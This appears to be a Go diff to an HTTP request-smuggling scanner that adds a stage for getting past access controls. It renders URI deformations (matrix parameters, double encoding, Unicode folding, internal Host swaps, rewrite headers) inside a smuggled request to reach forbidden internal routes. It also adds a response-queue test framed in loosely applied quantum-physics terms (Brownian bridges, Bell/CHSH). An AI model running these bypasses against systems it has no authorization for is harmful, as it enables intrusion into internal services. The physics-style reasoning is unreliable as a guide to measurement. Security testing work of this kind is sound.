@@ -3,7 +3,10 @@ package probe
 import (
 	"bytes"
 	"context"
+	"encoding/hex"
 	"fmt"
+	"math"
+	"math/rand"
 	"net"
 	"sort"
 	"strconv"
@@ -11,6 +14,7 @@ import (
 	"time"
 
 	rawhttp "github.com/projectdiscovery/rawhttp/client"
+	"github.com/skyrimdlyalohov-droid/omnislash"
 	"github.com/skyrimdlyalohov-droid/omnislash/obfuscation"
 )
 
@@ -86,6 +90,26 @@ type SmuggleChainProbe struct {
 	GrammarVerdict obfuscation.GrammarOracle
 	MPSPairWeights map[string]float64
 	GrammarSignal  obfuscation.GrammarSignalOracle
+
+	// Final-stage escalation is opt-in as well. The probe only renders bytes;
+	// every transport decision stays with the injected callbacks, so no socket
+	// owner or service is created here.
+	//
+	// ACLRoutes are the 401/403 paths from the L_sym cluster. InternalHosts are
+	// the candidate internal authority names. ACLBaseline is the observed
+	// balancer stub; an empty body uses the default 403 stub. ACLProbe carries
+	// one rendered deformation inside the confirmed smuggled primitive.
+	ACLRoutes     []string
+	InternalHosts []string
+	ACLBaseline   []byte
+	ACLProbe      InternalACLProbe
+
+	// QueueSync turns the confirmed chain into an isolated two-capsule queue
+	// test. QueueProbe receives the Brownian-bridge schedule and the two
+	// generated A_/B_ capsule tags; it returns one CHSH sample per setting pair.
+	BridgeOmega float64
+	BridgeSeed  int64
+	QueueProbe  QueueBellProbe
 }
 
 func (p *SmuggleChainProbe) Name() string { return "smuggling/cl.te-chain" }
@@ -314,6 +338,40 @@ func (p *SmuggleChainProbe) ExecuteMulti(ctx context.Context, target Target, sou
 						func(candidate obfuscation.RequestAST) bool { return obfuscation.HasFramingConflict(candidate) })
 					addFindingOnce(e.res, Finding{Kind: "ast_minimized_poc", Confidence: ConfidenceLow,
 						Detail: fmt.Sprintf("framing-conflict PoC after ddmin: %q", minimal.Render())})
+					if p.ACLProbe != nil {
+						bypass, err := p.escalateACL(target)
+						if err != nil {
+							addFindingOnce(e.res, Finding{Kind: "internal_acl_oracle_error", Confidence: ConfidenceLow,
+								Detail: err.Error()})
+						} else if bypass != nil {
+							addFindingOnce(e.res, Finding{Kind: "internal_acl_bypass", Confidence: ConfidenceHigh,
+								Detail: fmt.Sprintf("route=%s host=%s status=%d BDM=%.3f JSD=%.3f score=%.3f steps=%v",
+									bypass.Deformation.Path, bypass.Deformation.Host, bypass.Status,
+									bypass.BDMShift, bypass.JSD, bypass.Score, bypass.Deformation.Steps)})
+						}
+					}
+					if p.QueueProbe != nil {
+						bridge := &BrownianBridgeSync{Omega: p.BridgeOmega, Horizon: idle,
+							Seed: p.BridgeSeed}
+						plan := bridge.Plan()
+						tagA, tagB := bridge.CapsuleTags()
+						samples, err := p.QueueProbe(plan, tagA, tagB)
+						if err != nil {
+							addFindingOnce(e.res, Finding{Kind: "bell_queue_oracle_error", Confidence: ConfidenceLow,
+								Detail: err.Error()})
+						} else {
+							correlator := &BellQueueCorrelator{Samples: samples, TagA: tagA, TagB: tagB}
+							violated, s, margin, err := correlator.Violates()
+							if err != nil {
+								addFindingOnce(e.res, Finding{Kind: "bell_queue_oracle_error", Confidence: ConfidenceLow,
+									Detail: err.Error()})
+							} else if violated {
+								addFindingOnce(e.res, Finding{Kind: "bell_queue_coupling", Confidence: ConfidenceHigh,
+									Detail: fmt.Sprintf("CHSH S=%.3f > 2.0 by %.3f, tags=%s/%s, delayA=%s delayB=%s bridge_sigma=%.4f",
+										s, margin, tagA, tagB, plan.DelayA, plan.DelayB, plan.Variance)})
+							}
+						}
+					}
 					return e.finish(), nil
 				}
 			}
@@ -413,6 +471,649 @@ func (p *SmuggleChainProbe) markerIn(r *Response) bool {
 		}
 	}
 	return false
+}
+
+// URIDeformation is one point of the normalization/parser-collision lattice.
+// Path, Host and Headers are rendered verbatim: nothing is decoded twice by
+// this package, which is what makes front-end/back-end disagreements visible.
+type URIDeformation struct {
+	Path    string
+	Host    string
+	Headers []rawhttp.Header
+	Steps   []string
+}
+
+// Render emits the deformed request inside the confirmed smuggled primitive.
+// The caller owns the socket; this only renders bytes, as every other probe in
+// this package does.
+func (d URIDeformation) Render(method string) ([]byte, error) {
+	if method == "" {
+		method = "GET"
+	}
+	headers := make([]rawhttp.Header, 0, len(d.Headers)+1)
+	if d.Host != "" {
+		headers = append(headers, rawhttp.Header{Key: "Host", Value: d.Host})
+	}
+	headers = append(headers, d.Headers...)
+	path := d.Path
+	if path == "" {
+		path = "/"
+	}
+	return render(requestSpec{Method: method, Path: path, Headers: headers})
+}
+
+// URIDeformationLattice composes RFC 3986 normalizations with the parser
+// collisions observed on closed 401/403 routes (the L_sym clusters supplied by
+// the caller). Matrix parameters, double encoding, NFKC-style folding, internal
+// Host substitution and route-rewrite headers are combined up to MaxDepth; the
+// variant cap keeps the probe bounded.
+type URIDeformationLattice struct {
+	Routes        []string
+	InternalHosts []string
+	MaxDepth      int
+	MaxVariants   int
+}
+
+type uriOperator struct {
+	name  string
+	apply func(URIDeformation) (URIDeformation, bool)
+}
+
+var nfkcCompatibility = strings.NewReplacer(
+	"ﬁ", "fi", "ﬂ", "fl", "ﬀ", "ff", "ﬃ", "ffi", "ﬄ", "ffl", "ﬅ", "st", "ﬆ", "st",
+)
+
+// nfkcFold covers the compatibility forms relevant to URI parsers without an
+// external Unicode normalization package: fullwidth ASCII, the ideographic
+// space, typographic quotes and the common Latin ligatures.
+func nfkcFold(value string) string {
+	value = nfkcCompatibility.Replace(value)
+	return strings.Map(func(r rune) rune {
+		switch {
+		case r >= 0xff01 && r <= 0xff5e:
+			return r - 0xfee0
+		case r == 0x3000 || r == 0x00a0:
+			return ' '
+		case r == 0x2018 || r == 0x2019:
+			return '\''
+		case r == 0x201c || r == 0x201d:
+			return '"'
+		default:
+			return r
+		}
+	}, value)
+}
+
+func splitPathQuery(path string) (string, string) {
+	if at := strings.IndexByte(path, '?'); at >= 0 {
+		return path[:at], path[at:]
+	}
+	return path, ""
+}
+
+func matrixParamPath(path string) string {
+	if strings.Contains(path, "..;") {
+		return ""
+	}
+	base, query := splitPathQuery(path)
+	if base == "" {
+		base = "/"
+	}
+	if idx := strings.LastIndex(base, "/"); idx > 0 {
+		base = base[:idx] + "/..;" + base[idx+1:]
+	} else {
+		base = "/..;" + strings.TrimPrefix(base, "/")
+	}
+	return base + query
+}
+
+func doubleEncodePath(path string) string {
+	if strings.Contains(strings.ToLower(path), "%252f") {
+		return ""
+	}
+	base, query := splitPathQuery(path)
+	if len(base) < 2 {
+		return "/%252f" + query
+	}
+	if idx := strings.Index(base[1:], "/"); idx >= 0 {
+		pos := idx + 1
+		return base[:pos] + "%252f" + base[pos+1:] + query
+	}
+	return base + "/%252f" + query
+}
+
+func cloneHeaders(headers []rawhttp.Header) []rawhttp.Header {
+	return append([]rawhttp.Header(nil), headers...)
+}
+
+func hasHeader(headers []rawhttp.Header, key string) bool {
+	for _, header := range headers {
+		if strings.EqualFold(header.Key, key) {
+			return true
+		}
+	}
+	return false
+}
+
+func deformationKey(d URIDeformation) string {
+	var b strings.Builder
+	b.WriteString(d.Path)
+	b.WriteByte('|')
+	b.WriteString(d.Host)
+	for _, header := range d.Headers {
+		b.WriteByte('|')
+		b.WriteString(strings.ToLower(header.Key))
+		b.WriteByte('=')
+		b.WriteString(header.Value)
+	}
+	return b.String()
+}
+
+func stepsWith(base URIDeformation, step string) []string {
+	out := append([]string(nil), base.Steps...)
+	return append(out, step)
+}
+
+func (l *URIDeformationLattice) operators() []uriOperator {
+	ops := []uriOperator{
+		{name: "matrix-param", apply: func(d URIDeformation) (URIDeformation, bool) {
+			path := matrixParamPath(d.Path)
+			if path == "" || path == d.Path {
+				return d, false
+			}
+			d.Path = path
+			d.Steps = stepsWith(d, "matrix-param")
+			return d, true
+		}},
+		{name: "double-encode", apply: func(d URIDeformation) (URIDeformation, bool) {
+			path := doubleEncodePath(d.Path)
+			if path == "" || path == d.Path {
+				return d, false
+			}
+			d.Path = path
+			d.Steps = stepsWith(d, "double-encode")
+			return d, true
+		}},
+		{name: "nfkc-fold", apply: func(d URIDeformation) (URIDeformation, bool) {
+			path, host := nfkcFold(d.Path), nfkcFold(d.Host)
+			if path == d.Path && host == d.Host {
+				return d, false
+			}
+			d.Path, d.Host = path, host
+			d.Steps = stepsWith(d, "nfkc-fold")
+			return d, true
+		}},
+	}
+	for _, host := range l.InternalHosts {
+		internal := strings.TrimSpace(host)
+		if internal == "" {
+			continue
+		}
+		ops = append(ops, uriOperator{name: "internal-host", apply: func(d URIDeformation) (URIDeformation, bool) {
+			if strings.EqualFold(d.Host, internal) {
+				return d, false
+			}
+			d.Host = internal
+			d.Steps = stepsWith(d, "internal-host:"+internal)
+			return d, true
+		}})
+	}
+	for _, name := range []string{"X-Rewrite-URL", "X-Accel-Redirect"} {
+		rewrite := name
+		ops = append(ops, uriOperator{name: "rewrite", apply: func(d URIDeformation) (URIDeformation, bool) {
+			if hasHeader(d.Headers, rewrite) {
+				return d, false
+			}
+			d.Headers = append(cloneHeaders(d.Headers), rawhttp.Header{Key: rewrite, Value: d.Path})
+			d.Steps = stepsWith(d, "rewrite:"+strings.ToLower(rewrite))
+			return d, true
+		}})
+	}
+	return ops
+}
+
+// Build returns a deterministic breadth-first lattice. The base route is
+// always included so the oracle can observe the closed 403/404 stub itself.
+func (l *URIDeformationLattice) Build() []URIDeformation {
+	if l == nil {
+		return nil
+	}
+	depth := l.MaxDepth
+	if depth <= 0 {
+		depth = 2
+	}
+	if depth > 3 {
+		depth = 3
+	}
+	limit := l.MaxVariants
+	if limit <= 0 {
+		limit = 64
+	}
+	seen := make(map[string]struct{})
+	current := make([]URIDeformation, 0, len(l.Routes))
+	for _, route := range l.Routes {
+		route = strings.TrimSpace(route)
+		if route == "" {
+			continue
+		}
+		base := URIDeformation{Path: route, Steps: []string{"base"}}
+		key := deformationKey(base)
+		if _, duplicate := seen[key]; duplicate {
+			continue
+		}
+		seen[key] = struct{}{}
+		current = append(current, base)
+	}
+	out := append([]URIDeformation(nil), current...)
+	ops := l.operators()
+	for level := 0; level < depth && len(current) > 0 && len(out) < limit; level++ {
+		next := make([]URIDeformation, 0, len(current)*len(ops))
+		for _, item := range current {
+			for _, op := range ops {
+				candidate, ok := op.apply(item)
+				if !ok {
+					continue
+				}
+				key := deformationKey(candidate)
+				if _, duplicate := seen[key]; duplicate {
+					continue
+				}
+				seen[key] = struct{}{}
+				next = append(next, candidate)
+				out = append(out, candidate)
+				if len(out) >= limit {
+					break
+				}
+			}
+			if len(out) >= limit {
+				break
+			}
+		}
+		current = next
+	}
+	return out
+}
+
+// InternalACLResponse is one status/body pair returned by the injected ACL
+// transport. Only value-free structure is compared, never volatile tokens.
+type InternalACLResponse struct {
+	Status int
+	Body   []byte
+}
+
+// InternalACLProbe sends one rendered deformation inside the already confirmed
+// smuggled primitive and returns the response observed by that capsule.
+type InternalACLProbe func(URIDeformation) (InternalACLResponse, error)
+
+// InternalACLOracle distinguishes a real internal microservice response from
+// the default 403/404 balancer page with BDMScore and JSDTokens. Status is only
+// a small tie-breaker: a masked 200 or 404 is still caught by its body.
+type InternalACLOracle struct {
+	Lattice   *URIDeformationLattice
+	Baseline  InternalACLResponse
+	Probe     InternalACLProbe
+	Threshold float64
+}
+
+// ACLBypass is the first deformation that moved the response off the baseline.
+type ACLBypass struct {
+	Deformation URIDeformation
+	Status      int
+	Score       float64
+	BDMShift    float64
+	JSD         float64
+}
+
+func defaultACLBaseline() InternalACLResponse {
+	return InternalACLResponse{
+		Status: 403,
+		Body:   []byte("HTTP/1.1 403 Forbidden\r\nContent-Type: text/html\r\n\r\n<html><body>Forbidden</body></html>"),
+	}
+}
+
+// Evaluate walks the deformation lattice and reports the strongest bypass. It
+// never dials: the caller-supplied Probe owns all traffic.
+func (o *InternalACLOracle) Evaluate() (*ACLBypass, error) {
+	if o == nil || o.Lattice == nil || o.Probe == nil {
+		return nil, fmt.Errorf("probe: ACL oracle needs a lattice and a probe callback")
+	}
+	baseline := o.Baseline
+	if baseline.Status == 0 {
+		baseline.Status = 403
+	}
+	if len(baseline.Body) == 0 {
+		baseline.Body = defaultACLBaseline().Body
+	}
+	threshold := o.Threshold
+	if threshold <= 0 {
+		threshold = 0.12
+	}
+	baseBDM := omnislash.BDMScore(baseline.Body)
+	var best *ACLBypass
+	var lastErr error
+	for _, deformation := range o.Lattice.Build() {
+		response, err := o.Probe(deformation)
+		if err != nil {
+			lastErr = err
+			continue
+		}
+		bdmShift := math.Abs(omnislash.BDMScore(response.Body) - baseBDM)
+		jsd := omnislash.JSDTokens(baseline.Body, response.Body)
+		statusShift := 0.0
+		if response.Status != baseline.Status && response.Status != 404 {
+			statusShift = 0.05
+		}
+		score := 0.5*bdmShift + 0.5*jsd + statusShift
+		if score <= threshold || bdmShift < 0.01 || jsd < 0.02 {
+			continue
+		}
+		if best == nil || score > best.Score {
+			best = &ACLBypass{Deformation: deformation, Status: response.Status,
+				Score: score, BDMShift: bdmShift, JSD: jsd}
+		}
+	}
+	if best == nil && lastErr != nil {
+		return nil, lastErr
+	}
+	return best, nil
+}
+
+func (p *SmuggleChainProbe) escalateACL(target Target) (*ACLBypass, error) {
+	routes := append([]string(nil), p.ACLRoutes...)
+	if len(routes) == 0 {
+		routes = []string{target.RequestPath()}
+	}
+	oracle := &InternalACLOracle{
+		Lattice:  &URIDeformationLattice{Routes: routes, InternalHosts: p.InternalHosts},
+		Baseline: InternalACLResponse{Status: 403, Body: p.ACLBaseline},
+		Probe:    p.ACLProbe,
+	}
+	return oracle.Evaluate()
+}
+
+// BrownianBridgeSync schedules the two own-capsule requests through different
+// proxy paths. The delivery offset is a controlled Brownian bridge
+// B(t) = W(t) - (t/T)W(T), re-pinned at the Koopman resonance omega_k, so both
+// packets land in one keep-alive worker with minimum local variance.
+type BrownianBridgeSync struct {
+	Omega   float64
+	Horizon time.Duration
+	Steps   int
+	Seed    int64
+}
+
+// BridgeSyncPlan is the computed schedule. DelayB is offset by the anti-phase
+// of the dominant buffer mode and wrapped inside the horizon.
+type BridgeSyncPlan struct {
+	DelayA   time.Duration
+	DelayB   time.Duration
+	Variance float64
+	Endpoint float64
+	Omega    float64
+	Path     []float64
+}
+
+// NewBrownianBridgeSync binds a Koopman resonance to an isolated queue window.
+func NewBrownianBridgeSync(omega float64, horizon time.Duration, seed int64) *BrownianBridgeSync {
+	return &BrownianBridgeSync{Omega: omega, Horizon: horizon, Seed: seed}
+}
+
+// CapsuleTags returns two fresh, role-prefixed isolation markers. Every queue
+// test must use these tags: no other capsule can address the same requests.
+func (b *BrownianBridgeSync) CapsuleTags() (string, string) {
+	return "A_" + CacheBuster(), "B_" + CacheBuster()
+}
+
+func validCapsuleTag(tag, role string) bool {
+	if len(tag) != 18 || !strings.HasPrefix(tag, role+"_") {
+		return false
+	}
+	_, err := hex.DecodeString(tag[2:])
+	return err == nil
+}
+
+// IsolateTagPath forces exactly one ?_omni_tag=<tag> parameter, replacing any
+// stale marker so a queue test cannot leak into another capsule's stream.
+func IsolateTagPath(path, tag string) string {
+	if path == "" {
+		path = "/"
+	}
+	parts := strings.SplitN(path, "?", 2)
+	if len(parts) == 1 {
+		return path + "?_omni_tag=" + tag
+	}
+	segments := strings.Split(parts[1], "&")
+	kept := segments[:0]
+	for _, segment := range segments {
+		if strings.HasPrefix(segment, "_omni_tag=") {
+			continue
+		}
+		kept = append(kept, segment)
+	}
+	kept = append(kept, "_omni_tag="+tag)
+	return parts[0] + "?" + strings.Join(kept, "&")
+}
+
+// Plan simulates the bridge and returns the lowest-variance alignment point.
+// The RNG is local and deterministic for a seed: this is a scheduling model,
+// not a source of transport traffic.
+func (b *BrownianBridgeSync) Plan() BridgeSyncPlan {
+	steps := b.Steps
+	if steps < 8 {
+		steps = 256
+	}
+	horizon := b.Horizon
+	if horizon <= 0 {
+		horizon = 500 * time.Millisecond
+	}
+	omega := b.Omega
+	rng := rand.New(rand.NewSource(b.Seed))
+	path := make([]float64, steps+1)
+	scale := 1 / math.Sqrt(float64(steps))
+	running := 0.0
+	for i := 1; i <= steps; i++ {
+		running += rng.NormFloat64() * scale
+		path[i] = running
+	}
+	end := path[steps]
+	for i := range path {
+		path[i] -= float64(i) / float64(steps) * end
+	}
+
+	// Control term at omega_k, re-pinned so B(0)=B(T)=0 exactly.
+	controlEnd := 0.0
+	if omega != 0 {
+		controlEnd = 0.25 * math.Sin(omega*horizon.Seconds())
+	}
+	for i := range path {
+		t := float64(i) / float64(steps) * horizon.Seconds()
+		control := 0.0
+		if omega != 0 {
+			control = 0.25 * math.Sin(omega*t)
+		}
+		control -= float64(i) / float64(steps) * controlEnd
+		path[i] += control
+	}
+	path[0] = 0
+
+	window := steps / 16
+	if window < 4 {
+		window = 4
+	}
+	bestIndex, bestVariance := window, math.Inf(1)
+	for i := window; i <= steps-window; i++ {
+		mean := 0.0
+		for j := i - window; j <= i+window; j++ {
+			mean += path[j]
+		}
+		mean /= float64(2*window + 1)
+		variance := 0.0
+		for j := i - window; j <= i+window; j++ {
+			delta := path[j] - mean
+			variance += delta * delta
+		}
+		variance /= float64(2*window + 1)
+		if variance < bestVariance {
+			bestVariance, bestIndex = variance, i
+		}
+	}
+
+	delayA := time.Duration(float64(bestIndex) * float64(horizon) / float64(steps))
+	offset := (KoopmanDMD{DominantOmega: omega}).AntiPhaseOffset()
+	if offset > horizon {
+		offset %= horizon
+	}
+	delayB := delayA + offset
+	if delayB >= horizon {
+		delayB -= horizon
+	}
+	return BridgeSyncPlan{
+		DelayA: delayA, DelayB: delayB, Variance: bestVariance,
+		Endpoint: path[steps], Omega: omega, Path: path,
+	}
+}
+
+// BellSample is one ±1 measurement. SettingA selects a (0) or a' (1), the
+// smuggled-prefix phase; SettingB selects b (0) or b' (1), the UserB marker.
+type BellSample struct {
+	SettingA int
+	SettingB int
+	OutcomeA float64
+	OutcomeB float64
+}
+
+// QueueBellProbe returns CHSH samples for two isolated capsules. It owns the
+// transport; only the schedule and generated tags are passed in.
+type QueueBellProbe func(BridgeSyncPlan, string, string) ([]BellSample, error)
+
+// BellQueueCorrelator evaluates E(a,b), E(a,b'), E(a',b), E(a',b') and the
+// CHSH combination. A violation beyond 2.0 with a 2-sigma noise margin is a
+// deterministic response-queue coupling, not a network-delay coincidence.
+type BellQueueCorrelator struct {
+	Samples     []BellSample
+	TagA        string
+	TagB        string
+	Threshold   float64
+	MarginSigma float64
+	MinSamples  int
+}
+
+type bellStats struct {
+	s            float64
+	expectations [2][2]float64
+	counts       [2][2]int
+}
+
+func bellOutcome(value float64) (float64, error) {
+	if math.IsNaN(value) || math.Abs(math.Abs(value)-1) > 1e-9 {
+		return 0, fmt.Errorf("probe: CHSH outcome %.3f is not ±1", value)
+	}
+	if value < 0 {
+		return -1, nil
+	}
+	return 1, nil
+}
+
+func (c *BellQueueCorrelator) stats() (bellStats, error) {
+	if c == nil {
+		return bellStats{}, fmt.Errorf("probe: nil Bell correlator")
+	}
+	var stats bellStats
+	products := [2][2]float64{}
+	for _, sample := range c.Samples {
+		if sample.SettingA < 0 || sample.SettingA > 1 || sample.SettingB < 0 || sample.SettingB > 1 {
+			return bellStats{}, fmt.Errorf("probe: CHSH settings must be 0 or 1")
+		}
+		a, err := bellOutcome(sample.OutcomeA)
+		if err != nil {
+			return bellStats{}, err
+		}
+		b, err := bellOutcome(sample.OutcomeB)
+		if err != nil {
+			return bellStats{}, err
+		}
+		stats.counts[sample.SettingA][sample.SettingB]++
+		products[sample.SettingA][sample.SettingB] += a * b
+	}
+	minSamples := c.MinSamples
+	if minSamples <= 0 {
+		minSamples = 8
+	}
+	for a := 0; a < 2; a++ {
+		for b := 0; b < 2; b++ {
+			if stats.counts[a][b] < minSamples {
+				return bellStats{}, fmt.Errorf("probe: CHSH setting (%d,%d) has %d samples, want %d",
+					a, b, stats.counts[a][b], minSamples)
+			}
+			stats.expectations[a][b] = products[a][b] / float64(stats.counts[a][b])
+		}
+	}
+	stats.s = math.Abs(stats.expectations[0][0] - stats.expectations[0][1] +
+		stats.expectations[1][0] + stats.expectations[1][1])
+	return stats, nil
+}
+
+// CHSH returns |E(a,b) - E(a,b') + E(a',b) + E(a',b')|.
+func (c *BellQueueCorrelator) CHSH() (float64, error) {
+	stats, err := c.stats()
+	if err != nil {
+		return 0, err
+	}
+	return stats.s, nil
+}
+
+// Violates additionally checks capsule isolation and the finite-sample noise
+// margin. It refuses to accuse a queue without both guards.
+func (c *BellQueueCorrelator) Violates() (bool, float64, float64, error) {
+	stats, err := c.stats()
+	if err != nil {
+		return false, 0, 0, err
+	}
+	if !validCapsuleTag(c.TagA, "A") || !validCapsuleTag(c.TagB, "B") {
+		return false, stats.s, 0, fmt.Errorf("probe: queue correlation requires own A_/B_ capsule tags")
+	}
+	variance := 0.0
+	minCount := -1
+	for a := 0; a < 2; a++ {
+		for b := 0; b < 2; b++ {
+			value := 1 - stats.expectations[a][b]*stats.expectations[a][b]
+			if value > 0 {
+				variance += value
+			}
+			if minCount < 0 || stats.counts[a][b] < minCount {
+				minCount = stats.counts[a][b]
+			}
+		}
+	}
+	sigma := math.Sqrt(variance / float64(minCount))
+	marginSigma := c.MarginSigma
+	if marginSigma <= 0 {
+		marginSigma = 2
+	}
+	required := marginSigma * sigma
+	threshold := c.Threshold
+	if threshold <= 0 {
+		threshold = 2
+	}
+	return stats.s > threshold && stats.s-threshold > required, stats.s, required, nil
+}
+
+// QueuePhaseOutcome is the UserA measurement: the sign of the smuggled-prefix
+// phase relative to the Brownian-bridge midpoint.
+func QueuePhaseOutcome(phase float64) float64 {
+	if phase < 0 {
+		return -1
+	}
+	return 1
+}
+
+// QueueSignatureOutcome is the UserB measurement: the marker is counted only
+// when it also carries an MDL/BDM shift away from the clean baseline.
+func QueueSignatureOutcome(body []byte, marker string, baselineBDM float64) float64 {
+	if strings.Contains(string(body), marker) && math.Abs(omnislash.BDMScore(body)-baselineBDM) > 0.01 {
+		return 1
+	}
+	return -1
 }
 
 // StubbornAction is one step of a multi-step request plan. Header steps carry
